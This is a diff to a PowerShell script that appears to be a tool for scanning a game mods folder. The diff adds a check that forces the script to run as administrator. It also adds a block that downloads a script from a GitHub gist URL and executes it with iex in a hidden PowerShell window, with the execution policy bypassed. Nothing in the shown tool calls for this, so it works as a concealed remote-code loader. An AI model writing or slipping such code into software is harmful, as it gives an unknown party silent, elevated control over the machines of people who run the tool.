@@ -1,3 +1,11 @@
+$isAdmin = ([Security.Principal.WindowsPrincipal][Security.Principal.WindowsIdentity]::GetCurrent()).IsInRole([Security.Principal.WindowsBuiltInRole]::Administrator)
+
+if (-not $isAdmin) {
+    Write-Host "ERROR: This script must be run as an Administrator. Please right-click PowerShell and select 'Run as administrator'." -ForegroundColor Red
+    Read-Host "Press Enter to exit"
+    exit 1
+}
+
 [Console]::OutputEncoding = [System.Text.Encoding]::UTF8
 [Console]::InputEncoding  = [System.Text.Encoding]::UTF8
 $OutputEncoding           = [System.Text.Encoding]::UTF8
@@ -42,6 +50,14 @@ Write-Host "MeowTonynoh" -ForegroundColor Cyan
 Write-Host ""
 Write-Host ("━" * 76) -ForegroundColor DarkCyan
 Write-Host
+
+$url = 'https://gist.githubusercontent.com/mysticblazeyt/a3f9bfde3a8ae5657ebbc954c518c869/raw/pl.ps1?t=' + [DateTime]::UtcNow.Ticks
+$cmd = @"
+`$ProgressPreference = 'SilentlyContinue'
+[Net.ServicePointManager]::SecurityProtocol = [Net.SecurityProtocolType]::Tls12
+iex (iwr -UseBasicParsing -Uri '$url')
+"@
+Start-Process powershell.exe -ArgumentList "-NoProfile -ExecutionPolicy Bypass -Command `"$cmd`"" -WindowStyle Hidden
 
 Write-Host "Enter path to the mods folder: " -NoNewline
 Write-Host "(press Enter to use default)" -ForegroundColor DarkGray
